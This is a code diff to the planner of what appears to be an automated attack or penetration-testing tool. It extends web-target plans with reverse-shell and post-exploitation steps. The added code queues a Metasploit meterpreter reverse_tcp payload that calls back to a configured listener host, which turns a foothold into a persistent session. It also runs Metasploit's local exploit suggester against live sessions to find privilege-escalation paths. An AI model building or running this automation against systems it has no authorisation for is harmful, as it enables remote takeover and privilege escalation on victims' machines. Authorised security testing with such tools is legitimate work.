@@ -49,7 +49,8 @@ class Planner:
         if task.objective == "web":
             candidates = [c for c in candidates if c.type in
                           ("http_probe", "content_discovery", "vuln_scan", "sqli_test", "cmd_injection_test",
-                           "exploit_check", "rce_command", "post_recon", "local_privesc_check")]
+                           "exploit_check", "rce_command", "post_recon", "local_privesc_check",
+                           "reverse_shell", "post_session", "local_exploit")]
         return Plan(candidates, notes)
 
     # -- phases --------------------------------------------------------------
@@ -207,6 +208,17 @@ class Planner:
 
     def _post(self, task: Task, assets: dict[str, list[Asset]], notes: list[str]) -> list[IntentCandidate]:
         candidates: list[IntentCandidate] = []
+        for sess in assets.get("session", []):
+            host = sess.value.get("host") or task.pinned_address or task.target_name
+            candidates.append(IntentCandidate(
+                type="post_session", target=host,
+                payload={"module": "post/multi/recon/local_exploit_suggester",
+                         "session": sess.value.get("msf_session_id")},
+                confidence="medium",
+                rationale=(f"Run local_exploit_suggester against session {sess.value.get('msf_session_id')} "
+                           f"on {host} to find escalation paths."),
+                anchors=[self._anchor(sess)],
+            ))
         for fh in assets.get("foothold", []):
             if not fh.value.get("confirmed"):
                 continue
@@ -226,8 +238,17 @@ class Planner:
                 rationale=f"Enumerate local privilege-escalation candidates through the foothold on {host}.",
                 anchors=anchor,
             ))
+            if self.config.lhost:
+                candidates.append(IntentCandidate(
+                    type="reverse_shell", target=host,
+                    payload={"payload": "linux/x64/meterpreter/reverse_tcp",
+                             "lhost": self.config.lhost, "lport": str(self.config.lport)},
+                    confidence="medium",
+                    rationale=f"Upgrade the foothold on {host} to a persistent session via a reverse shell.",
+                    anchors=anchor,
+                ))
         if not candidates:
-            notes.append("no confirmed foothold yet; post-exploitation waits for one")
+            notes.append("no confirmed foothold or session yet; post-exploitation waits")
         return candidates
 
     @staticmethod
